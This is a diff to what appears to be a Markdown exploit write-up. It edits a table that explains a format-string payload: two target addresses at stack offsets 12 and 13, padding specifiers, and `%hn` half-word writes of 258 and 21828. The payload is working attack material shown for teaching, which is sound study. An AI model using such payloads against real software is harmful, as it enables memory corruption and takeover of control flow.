@@ -245,9 +245,9 @@ The payload maps out our parameters sequentially on the stack. The two target ad
 |---|---|---|
 | `\x12\x98\x04\x08` | High half target address | Offset 12 (`%12$`) |
 | `\x10\x98\x04\x08` | Low half target address | Offset 13 (`%13$`) |
-| `%250c` | Generates 250 characters of padding | N/A |
+| `%250c` | Generates 250 characters of padding | 
 | `%12$hn` | Writes cumulative count (258) to offset 12 | Points to High Target |
-| `%21570c` | Generates 21,570 additional characters | N/A |
+| `%21570c` | Generates 21,570 additional characters |
 | `%13$hn` | Writes cumulative count (21828) to offset 13 | Points to Low Target |
 
 Final payload structure:
